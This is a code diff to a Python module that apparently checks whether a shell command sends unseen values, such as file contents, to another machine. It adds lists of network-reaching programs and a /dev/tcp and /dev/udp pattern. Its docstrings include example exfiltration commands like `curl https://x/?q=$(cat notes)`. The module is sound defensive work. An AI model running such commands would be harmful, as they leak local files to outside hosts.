@@ -1,4 +1,4 @@
-"""Whether a word of a shell line holds a value the line itself does not show (docs/INVARIANTS.md §2.103).
+"""Whether a command sends another machine a value the line itself does not show (docs/INVARIANTS.md §2.103).
 
 `curl https://x/?q=$(cat notes)` sends a file away, and `for v in 1 2; do curl https://x/$v; done` sends
 what the operator can read. A value is shown when it is written in the line, however many variables it
@@ -14,7 +14,7 @@ import re
 from collections.abc import Sequence
 from dataclasses import dataclass, field
 
-from .assignments import DECLARING, assigned_names
+from .assignments import DECLARING, REDIRECT, assigned_names
 
 _NAME = re.compile(r"\$(?:\{([A-Za-z_]\w*)[^${}`]*\}|([A-Za-z_]\w*))")
 _OTHER_EXPANSION = re.compile(r"\$[^\s\"'%/.,;:=&|)\]]|`")
@@ -25,7 +25,51 @@ _A_DATE = re.compile(
     r"\s*date(?:\s+(?:-u|--utc|-I\w*|(?:-d\s*|--date[= ])(?:'[^'$`]*'|\"[^\"$`]*\"|[\w@.:+-]+)"
     r"|'\+[^'$`]*'|\"\+[^\"$`]*\"|\+[\w%:.-]+))*\s*"
 )
+#: `seq 1 30`: numbers the line holds.
+_NUMBERS = re.compile(r"\s*seq(?:\s+-?\d+){1,3}\s*")
 _GLOB = re.compile(r"[*?\[]")
+
+#: Programs torra runs without a tick that send their arguments to another machine, or look them up there.
+_ASKS_OUT = frozenset(
+    "curl dig host nslookup ping whois traceroute tracepath resolvectl systemd-resolve getent borg glxinfo".split()
+)
+#: Ones that do so only after one of these words.
+_ASKS_OUT_AFTER = {
+    "git": frozenset({"fetch", "pull", "clone", "ls-remote", "remote"}),
+    "snap": frozenset({"info", "find"}),
+    "docker": frozenset({"search"}),
+    "ss": frozenset({"dst", "src"}),
+}
+#: Ones that take a machine's name inside a word: `tar -tf host:file`, `lsof -i @host`.
+_HOST_MARK = {"tar": ":", "lsof": "@"}
+#: bash opens a connection for a redirect from this path.
+_SOCKET = re.compile(r"/dev/(?:tcp|udp)\b")
+
+#: `dig -f FILE`, alone or after dig's options without a value (`-4f FILE`).
+_DIG_FILE = re.compile(r"-[46dhimnruv]*f")
+
+
+def _looks_up_what_it_reads(program: str, words: Sequence[str]) -> bool:
+    """`dig -f FILE`, and `nslookup` with no name (or `-`), look up every line they read."""
+    if program == "dig":
+        return any(_DIG_FILE.match(w) for w in words[1:])
+    if program != "nslookup":
+        return False
+    pairs = zip(words, words[1:], strict=False)
+    names = [w for before, w in pairs if not REDIRECT.match(w) and not REDIRECT.fullmatch(before)]
+    return next((w for w in names if w == "-" or not w.startswith("-")), "-") == "-"
+
+
+def sent_words(program: str, words: Sequence[str]) -> Sequence[str]:
+    """The words of a command that reach another machine; none for a program that only works here."""
+    if program in _ASKS_OUT:
+        return words
+    if verbs := _ASKS_OUT_AFTER.get(program):
+        # A filter may be one word: `ss 'dst 10.0.0.1'`.
+        at = next((i for i, w in enumerate(words) if verbs & set(w.split())), len(words))
+        return words[at:]
+    mark = _HOST_MARK.get(program)
+    return [w for w in words if mark and mark in w]
 
 
 def _declared_values(argv: Sequence[str], names: Sequence[str]) -> list[tuple[str, str | None]]:
@@ -55,16 +99,31 @@ class LineValues:
     #: None stands for a value the line does not show.
     given: dict[str, list[str | None]] = field(default_factory=dict)
     printed: list[str] = field(default_factory=list)  # the text of each `$(...)`, SUBST in a word
-    fed: set[str] = field(default_factory=set)  # programs xargs hands the words it reads
+    fed: list[tuple[str, list[str]]] = field(default_factory=list)  # (program, argv) xargs adds to
+    sockets: list[str] = field(default_factory=list)  # words that name `/dev/tcp` or `/dev/udp`
 
     def note(self, pairs: Sequence[tuple[str, str | None]]) -> None:
         """Add (name, value) pairs. Every value counts, because a branch may skip any of them."""
         for name, value in pairs:
             self.given.setdefault(name, []).append(value)
 
+    def note_sockets(self, words: Sequence[str]) -> None:
+        """Keep the words that name a connection, from any part of the line (`done < /dev/tcp/x/80`)."""
+        self.sockets += [w for w in words if _SOCKET.search(w)]
+
+    def sends_unseen(self, program: str, words: Sequence[str], argv: Sequence[str]) -> bool:
+        """Whether a command sends a value the line does not show: `words` as written, `argv` expanded."""
+        at = next((i for i, w in enumerate(words) if w.rsplit("/", 1)[-1] == program), 0)
+        words = words[at:]
+        # The verb or the host may be in a variable: `F=$(cat f):x; tar -tf $F`.
+        sent = sent_words(program, words) or (words if sent_words(program, argv) else [])
+        return not all(map(self.shows, sent)) or _looks_up_what_it_reads(program, argv)
+
     def shows(self, word: str, seen: frozenset[str] = frozenset()) -> bool:
         """Whether everything `word` expands to is written in the line."""
-        if "SUBST" in word and not all(_A_DATE.fullmatch(p) for p in self.printed):
+        if "SUBST" in word and not all(
+            _A_DATE.fullmatch(p) or _NUMBERS.fullmatch(p) for p in self.printed
+        ):
             return False
         if _OTHER_EXPANSION.search(_NAME.sub("", word)):
             return False
